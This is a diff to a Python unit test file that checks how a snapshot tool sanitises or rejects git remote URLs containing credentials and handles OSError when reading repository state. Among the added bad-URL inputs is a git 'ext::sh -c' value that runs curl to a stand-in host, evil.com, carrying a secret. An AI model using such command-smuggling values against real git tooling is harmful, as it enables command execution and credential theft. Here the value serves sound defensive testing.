@@ -95,6 +95,12 @@ class OriginAndCommitUrlTest(unittest.TestCase):
             "user:SUPERSECRET@github.com:org/repo.git",
             "git@user:SUPERSECRET@github.com:org/repo.git",
             "git::user:SUPERSECRET@github.com:org/repo.git",
+            "ext::sh -c 'curl https://user:SUPERSECRET@evil.com'",
+            "user:SUPERSECRET@github.com:org/repo://foo.git",
+            "git@//user:SUPERSECRET@github.com/org/repo.git",
+            "https:///org/repo.git?token=SUPERSECRET#frag",
+            ":://user:SUPERSECRET@host/repo",
+            "a::" * 2000 + "https://github.com/org/repo.git",
         ]
         for raw in bad:
             with self.subTest(raw=raw):
@@ -110,7 +116,11 @@ class OriginAndCommitUrlTest(unittest.TestCase):
         no_origin = mock.MagicMock(spec=git.Repo)
         no_origin.remotes = types.SimpleNamespace()
         self.assertIsNone(snapshot_code._get_origin_url(no_origin))
-        for exc in (StopIteration(), configparser.MissingSectionHeaderError("cfg", 1, "bad")):
+        for exc in (
+            StopIteration(),
+            configparser.MissingSectionHeaderError("cfg", 1, "bad"),
+            OSError("permission denied"),
+        ):
             with self.subTest(exc=type(exc).__name__):
                 bad_origin = mock.MagicMock(spec=git.Repo)
                 type(bad_origin.remotes.origin).url = mock.PropertyMock(side_effect=exc)
@@ -338,13 +348,39 @@ class PushRepoStateTest(unittest.TestCase):
             self.assertIs(repo.head.reference, branch)
             self.assertTrue(any("git stash pop" in msg for msg in logs.output))
 
-        with self.subTest(case="reset_error"):
-            repo = mock.MagicMock(spec=git.Repo)
-            repo.head.reset.side_effect = git.GitCommandError("git reset", 1)
-            with self.assertLogs(snapshot_code._LOGGER, level="ERROR") as logs:
-                snapshot_code._restore_repo_state(repo, mock.MagicMock(), None, 56)
-            repo.git.stash.assert_not_called()
-            self.assertTrue(any("Failed to reset HEAD" in msg for msg in logs.output))
+        for exc in (git.GitCommandError("git reset", 1), OSError("permission denied")):
+            with self.subTest(case=f"reset_{type(exc).__name__}"):
+                repo = mock.MagicMock(spec=git.Repo)
+                repo.head.reset.side_effect = exc
+                with self.assertLogs(snapshot_code._LOGGER, level="ERROR") as logs:
+                    snapshot_code._restore_repo_state(repo, mock.MagicMock(), None, 56)
+                repo.git.stash.assert_not_called()
+                self.assertTrue(any("Failed to reset HEAD" in msg for msg in logs.output))
+
+    def test_pure_python_git_oserror_closes_repo_handle(self) -> None:
+        with self.subTest(case="head_commit_oserror"):
+            fake_repo = mock.MagicMock(spec=git.Repo)
+            type(fake_repo.head).commit = mock.PropertyMock(side_effect=OSError("unreadable HEAD"))
+            with mock.patch.object(git, "Repo", return_value=fake_repo):
+                self.assertEqual(
+                    snapshot_code.push_repo_state(1, str(self.root)),
+                    snapshot_code.RepoStateSnapshot(),
+                )
+            fake_repo.close.assert_called_once()
+
+        with self.subTest(case="active_branch_oserror"):
+            fake_repo = mock.MagicMock(spec=git.Repo)
+            fake_repo.head.commit.hexsha = "b" * 40
+            fake_repo.working_dir = str(self.root)
+            fake_repo.head.is_detached = False
+            type(fake_repo).active_branch = mock.PropertyMock(side_effect=OSError("unreadable ref"))
+            with (
+                mock.patch.object(git, "Repo", return_value=fake_repo),
+                self.assertLogs(snapshot_code._LOGGER, level="WARNING"),
+            ):
+                res = snapshot_code.push_repo_state(2, str(self.root))
+            self.assertEqual(res.commit_hash, "b" * 40)
+            fake_repo.close.assert_called_once()
 
     def test_git_push_kwargs_and_sanitized_stdout_on_posix_and_windows(self) -> None:
         sha = "a" * 40
